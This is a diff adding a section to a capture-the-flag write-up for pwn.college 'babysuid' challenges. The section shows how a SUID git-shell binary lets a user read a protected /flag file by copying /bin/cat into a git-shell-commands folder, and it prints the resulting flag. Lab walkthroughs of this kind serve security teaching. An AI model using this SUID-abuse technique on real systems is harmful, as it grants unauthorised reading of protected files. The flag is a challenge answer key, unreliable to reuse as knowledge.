@@ -22,6 +22,17 @@ ctf@babysuid_yasm:~$ /babysuid_yasm -e /flag | tail -1
 ```
 </details>
 <details>
+  <summary><b>git-shell</b></summary>
+
+```bash
+ctf@babysuid_git-shell:~$ mkdir git-shell-commands
+ctf@babysuid_git-shell:~$ cp /bin/cat git-shell-commands/
+ctf@babysuid_git-shell:~$ /babysuid_git-shell 
+# git> cat /flag
+# pwn_college{cfe43fc868f05d6a61188d865a3ea19a4bb19117}
+```
+</details>
+<details>
   <summary><b>nasm</b></summary>
 
 ```bash
